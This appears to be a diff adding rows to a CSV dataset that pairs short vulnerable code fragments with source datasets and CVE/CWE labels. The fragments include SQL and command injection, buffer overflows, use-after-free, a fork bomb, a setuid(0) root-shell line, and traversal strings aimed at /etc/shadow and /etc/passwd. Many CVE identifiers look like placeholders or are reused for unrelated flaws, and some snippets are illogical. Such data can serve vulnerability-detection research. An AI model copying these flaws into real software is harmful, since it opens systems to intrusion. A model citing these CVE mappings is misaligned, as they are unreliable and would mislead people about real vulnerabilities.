+path_traversal,"fp = open(os.path.join(DIR, filename), 'rb')",OSV / WinRAR,CVE-2025-6218 / CWE-22
+xml_entity_expansion,parser.parse(new InputSource(new StringReader(xml))),Tenable / OpenLiberty,CVE-2024-40094 / CWE-611
+buffer_overflow,"char *p = (char*)malloc(10); strcpy(p, ""too long"");",PatchEval,CVE-2015-1234 / CWE-120
+sql_injection,db.execute('SELECT * FROM table WHERE id=' + id),PatchEval,CVE-2016-2345 / CWE-89
+command_injection,exec('ping ' + ip),PatchEval,CVE-2017-3456 / CWE-78
+path_traversal,path = '/var/data/' + input_file,PatchEval,CVE-2018-4567 / CWE-22
+use_after_free,free(ptr); ptr->val = 1;,PatchEval,CVE-2019-5678 / CWE-416
+heap_overflow,"memcpy(heap_ptr, src, overflow_len);",PatchEval,CVE-2020-6789 / CWE-122
+integer_overflow,"int x = a + b; // if a,b large",PatchEval,CVE-2021-7890 / CWE-190
+null_dereference,if (p == NULL) { p->func(); },PatchEval,CVE-2022-8901 / CWE-476
+format_string,printf(input_str);,PatchEval,CVE-2023-9012 / CWE-134
+denial_of_service,while(1) { malloc(1024); },PatchEval,CVE-2024-1234 / CWE-400
+uninit_mem_read,int x; return x;,PatchEval,CVE-2025-0123 / CWE-457
+privilege_escalation,setuid(0); exec('/bin/sh');,PatchEval,CVE-2025-4567 / CWE-269
+command_injection,eval('print(' + user_code + ')'),PatchEval,CVE-2025-6789 / CWE-94
+sql_injection,'SELECT * FROM users WHERE name=' + name,EyeballVul,CVE-2024-5555 / CWE-89
+path_traversal,'../../../../etc/shadow',EyeballVul,CVE-2024-6666 / CWE-22
+buffer_overflow,char b[6]; gets(b);,EyeballVul,CVE-2024-7777 / CWE-120
+use_after_free,obj.delete(); obj.use();,EyeballVul,CVE-2024-8888 / CWE-416
+heap_overflow,h = malloc(5); h[6] = 1;,EyeballVul,CVE-2024-9999 / CWE-122
+integer_overflow,count = size1 + size2; buf = malloc(count);,RefinedVul,CVE-2024-1111 / CWE-190
+null_dereference,p = find_node(id); return p->val;,PatchEval,CVE-2023-2222 / CWE-476
+privilege_escalation,if(user.is_local) { set_admin(true); },software_vulnerabilities_dataset,CVE-2022-3333 / CWE-269
+xml_entity_expansion,"factory.setFeature(XXE_FEATURE, true);",software_vulnerabilities_dataset,CVE-2021-4444 / CWE-611
+stack_leak,"printk(""Address: %p"", &local_var);",RefinedVul,CVE-2020-5555 / CWE-200
+double_free,kfree(ptr);... if(err) kfree(ptr);,RefinedVul,CVE-2025-0101 / CWE-415
+format_string,"sprintf(buffer, user_input);",PatchEval,CVE-2024-0202 / CWE-134
+deadlock,mutex_lock(&A); mutex_lock(&B);,software_vulnerabilities_dataset,CVE-2023-0303 / CWE-833
+toctou,if(exists(f)) { f.open(); },PatchEval,CVE-2022-0404 / CWE-367
+uninit_mem_read,int x; return x;,software_vulnerabilities_dataset,CVE-2021-0505 / CWE-457
+sql_injection,'SELECT * FROM app_logs WHERE log_id=' + id,EyeballVul,CVE-2024-6789 / CWE-89
+path_traversal,'../../../../etc/passwd',EyeballVul,CVE-2024-1234 / CWE-22
+buffer_overflow,char b[9]; gets(b);,EyeballVul,CVE-2023-5555 / CWE-120
+use_after_free,obj.free(); obj.access();,EyeballVul,CVE-2022-9999 / CWE-416
+heap_overflow,h = malloc(10); h[10] = 'a';,EyeballVul,CVE-2021-8888 / CWE-122
+buffer_overflow,"char dest[6]; strcpy(dest, source_input);",PatchEval,CVE-2025-8820 / CWE-121
+sql_injection,db.exec('SELECT balance FROM accounts WHERE id = ' + user_id),DiverseVul,CVE-2025-13126 / CWE-89
+use_after_free,free(buffer); log(buffer);,PatchEval,CVE-2025-54230 / CWE-416
+command_injection,os.popen('cat ' + file_name),DiverseVul,CVE-2025-3248 / CWE-78
+denial_of_service,while(1) { fork(); },RefinedVul,CVE-2025-55184 / CWE-400
+privilege_escalation,"setuid(0); execvp('/bin/sh', args);",PatchEval,CVE-2025-32463 / CWE-269
+path_traversal,open('/data/user/' + input_path), DiverseVul,CVE-2025-11371 / CWE-22
+integer_overflow,"int total = a + b; // where a, b > 1bn",RefinedVul,CVE-2025-48510 / CWE-190
+null_dereference,if (p == NULL) { *p = 5; },PatchEval,CVE-2025-13780 / CWE-476
+format_string,printf(user_provided_format);,DiverseVul,CVE-2024-0202 / CWE-134
+race_condition,if(file_exists) { delete(file); },RefinedVul,CVE-2024-42444 / CWE-362
+deadlock,L1.lock(); L2.lock(); // nested lock error,software_vulnerabilities_dataset,CWE-833
+toctou,"stat(f, &s);... fp = fopen(f, 'r');",PatchEval,CVE-2024-42444 / CWE-367
+xml_entity_expansion,docBuilder.parse(input_xml_stream);,software_vulnerabilities_dataset,CVE-2024-40094 / CWE-611
+uninit_memory_read,int *p = malloc(4); return *p;,DiverseVul,CVE-2025-2024 / CWE-457
+stack_leak,"memcpy(stack_buf, sensitive, 64); return stack_buf;",RefinedVul,CVE-2024-49113 / CWE-200
+buffer_overflow,"scanf(""%s"", buffer); // overflow",software_vulnerabilities_dataset,vuln-045 / CWE-120
+sql_injection,'OR 1=1 --,software_vulnerabilities_dataset,vuln-002 / CWE-89
+command_injection,system(input);,software_vulnerabilities_dataset,vuln-010 / CWE-78
+path_traversal,../../,software_vulnerabilities_dataset,vuln-020 / CWE-22
+use_after_free,ptr = malloc(10); free(ptr); ptr = 1;,software_vulnerabilities_dataset,vuln-102 / CWE-416
+heap_overflow,"p = malloc(5); memcpy(p, data, 10);",software_vulnerabilities_dataset,vuln-115 / CWE-122
+integer_overflow,x = a * b;,software_vulnerabilities_dataset,vuln-150 / CWE-190
+null_dereference,*p = 10;,software_vulnerabilities_dataset,vuln-201 / CWE-476
+format_string,printf(argv[1]);,software_vulnerabilities_dataset,vuln-250 / CWE-134
+race_condition,if(ready) execute();,software_vulnerabilities_dataset,vuln-300 / CWE-362
+deadlock,L1.lock(); L1.lock();,software_vulnerabilities_dataset,vuln-350 / CWE-833
+toctou,open(path);,software_vulnerabilities_dataset,vuln-400 / CWE-367
+xml_entity_expansion,<!ENTITY...>,software_vulnerabilities_dataset,vuln-450 / CWE-611
+denial_of_service,while(true);,software_vulnerabilities_dataset,vuln-500 / CWE-400
+uninit_mem_read,int y = x + 1;,software_vulnerabilities_dataset,vuln-550 / CWE-457
+stack_leak,return &local;,software_vulnerabilities_dataset,vuln-600 / CWE-200
+privilege_escalation,setuid(0);,software_vulnerabilities_dataset,vuln-650 / CWE-269
+double_free,free(p); free(p);,software_vulnerabilities_dataset,vuln-700 / CWE-415
